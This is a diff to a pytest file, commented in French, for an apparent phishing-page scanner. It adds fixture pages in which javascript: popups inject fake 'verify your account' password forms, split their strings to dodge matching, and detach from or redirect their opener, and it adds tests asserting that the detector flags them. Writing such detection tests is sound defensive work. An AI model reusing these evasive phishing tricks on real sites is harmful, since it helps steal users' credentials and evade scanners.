@@ -49,7 +49,21 @@ ALERT = b"""<!doctype html><title>Alerte</title><p>Une page ordinaire, avec asse
 const t = document.getElementById("t");
 setTimeout(() => { t.innerHTML = "Votre comp" + "te sera <b>suspen" + "du</b> ce soir"; }, 2500);
 setTimeout(() => { t.textContent = "Bienvenue parmi nous"; }, 4500);</script>"""
+# Une popup ouverte sur une adresse `javascript:` : le navigateur ne l'annonce a personne.
+POPUP = b"""<!doctype html><title>Popup</title><p>Une page ordinaire, avec assez de mots.</p><script>
+const W = window.W = "<p>verify your acc" + "ount</p><fo" + "rm action='http://js.test/p'><input type='pass" + "word'></form>";
+setTimeout(() => { %s }, 1000);</script>"""
 PAGES = {
+    "/js-popup": POPUP % b"window.open('javascript:opener.W')",
+    "/js-popup-cadre": POPUP % b"""window.open("javascript:'<iframe id=f></iframe><script>setTimeout(() => { f.srcdoc = opener.W; }, 500)</scr" + "ipt>'")""",
+    # Remplie plus tard, sans adresse, et detachee de la page.
+    "/js-popup-ecrite": POPUP % b"""const p = window.open("javascript:void(0)");
+setTimeout(() => { p.opener = null; p.document.write(W); p.document.close(); }, 900)""",
+    "/js-popup-ailleurs": POPUP % b"""window.open("javascript:'<iframe src=http://ailleurs.test:9000/cadre></iframe>'")""",
+    "/js-popup-dessous": POPUP % b"""window.open("javascript:'<p>patientez</p><script>const W = opener.W; setTimeout(() => { document.body.innerHTML = W; }, 3000)</scr" + "ipt>'");
+setTimeout(() => { location.href = "http://ailleurs.test:9000/calme"; }, 1500)""",
+    "/js-popup-texte": POPUP % b"""window.W = "<p>Votre compte est suspen" + "du</p>"; window.open("javascript:opener.W")""",
+    "/js-popup-vide": POPUP % b"window.open('javascript:void(0)')",
     "/hop": b"""<!doctype html><title>Leurre</title><script src="/ext.js"></script>
 <iframe src="/cadre"></iframe><div id="h"></div><script>
 document.getElementById("h").attachShadow({mode: "open"}).innerHTML =
@@ -161,7 +175,9 @@ http.server.ThreadingHTTPServer(("0.0.0.0", 9000), H).serve_forever()
 
 _PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-jour.exe", "/efface", "/etape", "/ombre", "/adresse", "/fige", "/attente", "/retenue", "/impasse",
           "/passe-page", "/passe-ombre", "/passe-cadre", "/passe-depart", "/passe-ailleurs",
-          "/bref-vide", "/bref-cadre", "/bref-cadre-ombre", "/alerte", "/alerte-cadre")
+          "/bref-vide", "/bref-cadre", "/bref-cadre-ombre", "/alerte", "/alerte-cadre",
+          "/js-popup", "/js-popup-cadre", "/js-popup-ecrite", "/js-popup-ailleurs", "/js-popup-dessous",
+          "/js-popup-texte", "/js-popup-vide")
 
 
 @pytest.fixture(scope="module")
@@ -290,6 +306,10 @@ def test_quiet_page_stays_benign(captures):
     ("/bref-vide", "http://bref.test/p", "shadow-dom"),
     ("/bref-cadre", "http://bref.test/p", "/bref"),
     ("/bref-cadre-ombre", "http://bref.test/p", "/bref-ombre"),
+    ("/js-popup", "http://js.test/p", "about:blank"),
+    ("/js-popup-cadre", "http://js.test/p", "about:srcdoc"),
+    ("/js-popup-ailleurs", "http://cadre.test/p", "/cadre"),
+    ("/js-popup-ecrite", "http://js.test/p", "/js-popup-ecrite|about:blank"),
 ])
 def test_a_trap_shown_only_for_a_while_or_out_of_reach_counts(captures, path, action, source):
     r = captures[path]
@@ -301,6 +321,16 @@ def test_a_trap_shown_only_for_a_while_or_out_of_reach_counts(captures, path, ac
 def test_a_new_address_is_not_a_new_document(captures):
     # Un code obscurci, puis un formulaire : une seule page, donc deux indices qui se recoupent.
     assert captures["/adresse"]["verdict"] == "malicious"
+
+
+def test_a_popup_that_outlives_its_page_is_not_cleared(captures):
+    """Le navigateur ne l'a jamais annoncée, et la page qui répétait ses messages est partie."""
+    assert captures["/js-popup-dessous"]["verdict"] == "unknown"
+
+
+def test_a_popup_never_announced_still_tells_its_text(captures):
+    assert "Account suspended text" in {f["rule"] for f in captures["/js-popup-texte"]["static_findings"]}
+    assert captures["/js-popup-vide"]["verdict"] == "benign"
 
 
 def test_a_page_that_blocks_its_first_reading_is_not_cleared(captures):
